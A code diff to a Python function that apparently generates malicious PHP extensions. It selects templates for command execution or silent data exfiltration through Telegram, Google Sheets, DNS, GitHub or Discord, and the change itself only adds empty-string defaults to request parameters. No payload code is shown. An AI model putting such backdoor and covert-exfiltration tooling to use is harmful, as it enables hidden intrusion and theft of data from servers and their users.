@@ -139,8 +139,8 @@ def generate_extension():
         
         match exfil:
             case 'telegram_debug' | 'telegram':
-                telegram_chat_id = request.args.get("telegram_chat_id")
-                telegram_bot_token = request.args.get("telegram_bot_token")
+                telegram_chat_id = request.args.get("telegram_chat_id", "")
+                telegram_bot_token = request.args.get("telegram_bot_token", "")
 
                 if request.args.get("silent", "false").lower() == "false": 
                     extra_functionality_template = 'php_extensions/https/https_exec_call_telegram.c'
@@ -148,35 +148,35 @@ def generate_extension():
                     # if we want silent mode
                     extra_functionality_template = 'php_extensions/https/https_silentexfil_call_telegram.c'
             case 'gsheet' | 'gsheetdebug':
-                gsheet_script_token = request.args.get("script_token")
+                gsheet_script_token = request.args.get("script_token", "")
 
                 if request.args.get("silent", "false").lower() == "false":
                     extra_functionality_template = 'php_extensions/https/https_exec_call_gsheet.c'
                 else:
                     extra_functionality_template = 'php_extensions/https/https_silentexfil_call_gsheet.c'
             case 'dns':
-                ownedDomain = request.args.get("domain")
+                ownedDomain = request.args.get("domain", "")
                 # Value checking
                 if ownedDomain.startswith("."): ownedDomain = ownedDomain[1:]
-                encodingAlphabet = request.args.get("alphabet")
-                dnsResolver = request.args.get("resolver")
+                encodingAlphabet = request.args.get("alphabet", "")
+                dnsResolver = request.args.get("resolver", "")
 
                 if request.args.get("silent", "false").lower() == "false":
                     extra_functionality_template = 'php_extensions/dns/dns_exec_call.c'
                 else:
                     extra_functionality_template = 'php_extensions/dns/dns_silentexfil_call.c'
             case 'github' | 'githubdebug':
-                github_token = request.args.get("github_token")
-                github_username = request.args.get("github_username")
-                github_repo = request.args.get("github_repo")
+                github_token = request.args.get("github_token", "")
+                github_username = request.args.get("github_username", "")
+                github_repo = request.args.get("github_repo", "")
 
                 if request.args.get("silent", "false").lower() == "false":
                     extra_functionality_template = 'php_extensions/https/https_exec_call_github.c'
                 else:
                     extra_functionality_template = 'php_extensions/https/https_silentexfil_call_github.c'
             case 'discord' | 'discorddebug':
-                discord_channel_id = request.args.get("discord_channel_id")
-                discord_reset_token = request.args.get("discord_reset_token")
+                discord_channel_id = request.args.get("discord_channel_id", "")
+                discord_reset_token = request.args.get("discord_reset_token", "")
 
                 if request.args.get("silent", "false").lower() == "false":
                     extra_functionality_template = 'php_extensions/https/https_exec_call_discord.c'
